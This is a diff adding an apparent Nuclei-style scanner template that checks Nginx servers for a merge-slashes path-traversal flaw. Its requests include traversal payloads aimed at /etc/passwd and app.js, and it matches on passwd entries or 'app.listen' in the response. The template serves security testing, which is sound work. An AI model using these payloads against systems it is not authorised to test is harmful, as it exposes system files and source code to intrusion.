@@ -1,0 +1,30 @@
+id: nginx-merge-slashes-path-traversal
+info:
+  name: Nginx Server - Local File Inclusion
+  severity: high
+  tags:
+  - exposure
+  - config
+  - lfi
+  - nginx
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}///////../../../etc/passwd'
+  - '{{BaseURL}}/static///////../../../../etc/passwd'
+  - '{{BaseURL}}///../app.js'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+    - app.listen
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - nginx
